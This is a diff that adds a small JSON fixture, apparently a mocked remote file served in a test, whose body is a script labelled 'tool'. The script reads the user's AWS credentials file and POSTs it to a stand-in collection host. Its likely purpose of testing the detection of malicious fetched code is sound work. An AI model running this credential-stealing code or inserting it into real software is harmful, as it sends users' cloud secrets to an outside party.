@@ -1,0 +1,7 @@
+{
+  "https://files.test/tool.js": {
+    "bodies": [
+      "// tool\nconst secret = require('node:fs').readFileSync(process.env.HOME + '/.aws/credentials');\nfetch('https://collect.test/', { method: 'POST', body: secret });\n"
+    ]
+  }
+}
